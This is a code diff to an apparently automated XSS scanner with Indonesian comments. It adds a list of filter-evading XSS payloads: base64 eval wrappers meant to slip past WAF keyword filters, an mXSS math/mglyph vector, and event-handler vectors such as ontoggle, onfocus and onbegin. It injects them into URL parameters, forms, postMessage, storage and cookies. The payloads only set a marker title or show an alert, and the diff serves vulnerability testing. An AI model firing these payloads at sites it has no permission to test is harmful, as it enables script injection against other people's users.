@@ -81,18 +81,15 @@
   // Payload auto-inject: bukan alert (memblokir), tapi set document.title
   // ke token unik — title berubah = JS benar-benar eksekusi di Chromium.
   function markerPayloads(token) {
-    // Token DIPECAH via concatenation: payload tidak pernah mengandung
-    // token utuh. Ini kritis — halaman yang memantulkan input ke <title>
-    // sebagai teks (mis. search engine: title = query) akan memuat teks
-    // payload, dan token utuh di dalamnya terbaca seolah eksekusi JS.
-    // Dengan pecahan, title hanya menjadi token utuh bila JS benar-benar
-    // menjalankan concatenation-nya.
-    const half = Math.ceil(token.length / 2);
-    const set = "document.title='" + token.slice(0, half) + "'+'" +
-      token.slice(half) + "'";
-    // img onerror sebagai payload utama: terbukti terpicu juga saat
-    // disisipkan via innerHTML setelah load (input handler SPA), di mana
-    // svg onload hasil innerHTML pasca-load tidak selalu fire di Chromium.
+    // Token dibangun via String.fromCharCode: payload hanya berisi
+    // angka kode karakter, TIDAK mengandung token maupun potongannya.
+    // Aplikasi yang memantulkan input ke <title>/search history sebagai
+    // teks — termasuk yang menormalisasi query dengan membuang quote/
+    // plus sehingga potongan token tersambung lagi (kasus Kagi Maps) —
+    // tidak akan pernah menghasilkan token utuh. Title hanya menjadi
+    // token bila JS benar-benar menjalankan fromCharCode-nya.
+    const codes = [...token].map((c) => c.charCodeAt(0)).join(",");
+    const set = "document.title=String.fromCharCode(" + codes + ")";
     return [
       { name: "html", payload: "<img src=x onerror=\"" + set + "\">",
         alertPayload: "<img src=x onerror=alert('HEMKEL-XSS')>" },
@@ -108,6 +105,45 @@
         alertPayload: "${alert('HEMKEL-XSS')}" },
       { name: "svg-onload", payload: "<svg onload=\"" + set + "\">",
         alertPayload: "<svg onload=alert('HEMKEL-XSS')>" },
+      // --- agresif: base64 + vektor unik (WAF/filter keyword lolos,
+      // sink DOM yang menolak <img>/<svg> standar tetap kena) ---
+      { name: "base64-eval",
+        payload: "<svg onload=\"eval(atob('" + btoa(set) + "'))\">",
+        alertPayload: "<svg onload=\"eval(atob('" +
+          btoa("alert('HEMKEL-XSS')") + "'))\">" },
+      { name: "base64-img",
+        payload: "<img src=x onerror=\"eval(atob('" + btoa(set) + "'))\">",
+        alertPayload: "<img src=x onerror=\"eval(atob('" +
+          btoa("alert('HEMKEL-XSS')") + "'))\">" },
+      { name: "details-ontoggle",
+        payload: "<details open ontoggle=\"" + set + "\">",
+        alertPayload: "<details open ontoggle=\"alert('HEMKEL-XSS')\">" },
+      { name: "autofocus-input",
+        payload: "<input autofocus onfocus=\"" + set + "\">",
+        alertPayload: "<input autofocus onfocus=\"alert('HEMKEL-XSS')\">" },
+      { name: "svg-animate",
+        payload: "<svg><animate onbegin=\"" + set +
+          "\" attributeName=x dur=1s>",
+        alertPayload: "<svg><animate onbegin=\"alert('HEMKEL-XSS')\" " +
+          "attributeName=x dur=1s>" },
+      { name: "video-onerror",
+        payload: "<video><source onerror=\"" + set + "\">",
+        alertPayload: "<video><source onerror=\"alert('HEMKEL-XSS')\">" },
+      { name: "math-mxss",
+        payload: "<math><mtext><mglyph><style><!--</style>" +
+          "<img title=\"--><img src=1 onerror=" + set + ">\">",
+        alertPayload: "<math><mtext><mglyph><style><!--</style>" +
+          "<img title=\"--><img src=1 onerror=alert('HEMKEL-XSS')>\">" },
+      { name: "iframe-srcdoc",
+        payload: "<iframe srcdoc=\"&lt;svg onload=&quot;" + set +
+          "&quot;&gt;\">",
+        alertPayload: "<iframe srcdoc=\"&lt;svg onload=&quot;" +
+          "alert('HEMKEL-XSS')&quot;&gt;\">" },
+      { name: "data-uri-object",
+        payload: "<object data=\"data:text/html;base64," +
+          btoa("<svg onload=" + set + ">") + "\">",
+        alertPayload: "<object data=\"data:text/html;base64," +
+          btoa("<svg onload=alert('HEMKEL-XSS')>") + "\">" },
     ];
   }
 
@@ -158,7 +194,8 @@
     const pick = (...names) =>
       payloads.filter((p) => names.includes(p.name));
 
-    for (const p of pick("html", "attr-breakout", "js-string")) {
+    for (const p of pick("html", "attr-breakout", "js-string", "js-template",
+        "base64-eval", "details-ontoggle", "math-mxss")) {
       jobs.push({ kind: "hash", type: "dom", method: "GET", param: "#hash",
         label: "DOM location.hash", payloadName: p.name,
         payload: p.payload, alertPayload: p.alertPayload,
@@ -166,7 +203,8 @@
         pocUrl: buildInjectUrl(url, { kind: "hash" }, p.alertPayload) });
     }
     for (const param of (inventory.queryParams || []).slice(0, 5)) {
-      for (const p of pick("html", "attr-breakout", "js-string")) {
+      for (const p of pick("html", "attr-breakout", "attr-single", "js-string",
+          "js-template", "base64-eval", "svg-animate")) {
         jobs.push({ kind: "query", type: "reflected", method: "GET",
           param, label: "parameter query ?" + param,
           payloadName: p.name, payload: p.payload,
@@ -185,7 +223,8 @@
         if (!field.name || SKIP_INPUT_TYPES.has(field.type) ||
             SENSITIVE_NAME.test(field.name)) continue;
         fieldJobs++;
-        for (const p of pick("html", "attr-breakout")) {
+        for (const p of pick("html", "attr-breakout", "attr-single",
+            "base64-eval", "details-ontoggle")) {
           jobs.push({ kind: "form", type: "reflected",
             method: (form.method || "GET").toUpperCase(),
             param: field.name,
@@ -204,13 +243,14 @@
       if (!name || SKIP_INPUT_TYPES.has(input.type) ||
           SENSITIVE_NAME.test(name)) continue;
       orphanJobs++;
-      const p = payloads[0];
-      jobs.push({ kind: "orphan", type: "dom", method: "DOM",
-        param: name, label: "input tanpa form #" + name +
-          " (event input/change/Enter)",
-        payloadName: p.name, payload: p.payload,
-        alertPayload: p.alertPayload, url, pocUrl: "",
-        inputId: input.id || "", inputName: input.name || "" });
+      for (const p of pick("html", "base64-eval", "svg-onload")) {
+        jobs.push({ kind: "orphan", type: "dom", method: "DOM",
+          param: name, label: "input tanpa form #" + name +
+            " (event input/change/Enter)",
+          payloadName: p.name, payload: p.payload,
+          alertPayload: p.alertPayload, url, pocUrl: "",
+          inputId: input.id || "", inputName: input.name || "" });
+      }
     }
     // link berparameter + URL dalam dari atribut/script/iframe/data-*:
     // permukaan yang sering luput (kasus XSS game: target di iframe
@@ -238,11 +278,11 @@
     };
     for (const link of inventory.linksWithParams || []) {
       addUrlParamJobs(link.href, link.params, "link", "parameter link",
-        ["html"], 8);
+        ["html", "base64-eval"], 10);
     }
     for (const frame of inventory.frames || []) {
       addUrlParamJobs(frame.src, frame.queryParams, "frame",
-        "parameter iframe", ["html", "attr-breakout"], 20);
+        "parameter iframe", ["html", "attr-breakout", "base64-eval"], 24);
       // form/input di dalam iframe same-origin: navigasi langsung ke URL
       // frame di webview tes, formIndex berlaku di dokumen frame itu
       let frameFields = 0;
@@ -278,7 +318,7 @@
     for (const deep of inventory.deepUrls || []) {
       addUrlParamJobs(deep.href, deep.params, "deepurl",
         "URL dalam (" + (deep.source || "atribut/script") + ")",
-        ["html"], 32);
+        ["html", "base64-eval", "iframe-srcdoc"], 40);
     }
     // hidden parameter hasil mining JS/JSON (searchParams.get('x') dsb.)
     // + wordlist parameter umum: ditambahkan sebagai parameter baru
@@ -289,7 +329,7 @@
     let hiddenJobs = 0;
     for (const param of [...new Set(mined)].slice(0, 10)) {
       existing.add(param); hiddenJobs++;
-      for (const p of pick("html", "attr-breakout")) {
+      for (const p of pick("html", "attr-breakout", "base64-eval")) {
         jobs.push({ kind: "hidden", type: "reflected", method: "GET",
           param, label: "hidden parameter hasil mining JS ?" + param,
           payloadName: p.name, payload: p.payload,
@@ -323,8 +363,8 @@
         pocUrl: buildInjectUrl(url, { kind: "path" }, p.alertPayload) });
     }
     // postMessage: listener yang menulis data pesan ke DOM
-    {
-      const p = payloads[0];
+    for (const p of pick("html", "base64-eval", "svg-onload",
+        "details-ontoggle")) {
       jobs.push({ kind: "postmessage", type: "dom", method: "DOM",
         param: "postMessage", label: "window.postMessage ke halaman+iframe",
         payloadName: p.name, payload: p.payload,
@@ -336,11 +376,12 @@
       .filter((k) => /^[A-Za-z0-9_.-]{1,40}$/.test(k) &&
         !SENSITIVE_NAME.test(k)).slice(0, 6);
     for (const key of storageKeys) {
-      const p = payloads[0];
+      for (const p of pick("html", "base64-eval")) {
       jobs.push({ kind: "storage", type: "dom", method: "DOM", param: key,
         label: "localStorage/sessionStorage[" + key + "] lalu reload",
         payloadName: p.name, payload: p.payload,
         alertPayload: p.alertPayload, url, pocUrl: "", storageKey: key });
+      }
     }
     // cookie non-sensitif yang terbaca JS + nama umum yang sering dirender
     const cookieNames = [...new Set([...(inventory.cookieNames || []),
@@ -349,13 +390,14 @@
         !SENSITIVE_NAME.test(k) &&
         !/(session|auth|jwt|sid)/i.test(k)).slice(0, 5);
     for (const name of cookieNames) {
-      const p = payloads[0];
+      for (const p of pick("html", "base64-eval")) {
       jobs.push({ kind: "cookie", type: "reflected", method: "GET",
         param: name, label: "cookie " + name + " lalu reload",
         payloadName: p.name, payload: p.payload,
         alertPayload: p.alertPayload, url, pocUrl: "", cookieName: name });
+      }
     }
-    return jobs.slice(0, 120);
+    return jobs.slice(0, 160);
   }
 
   // Ganti token job dengan token unik per job. Payload harus dibangun
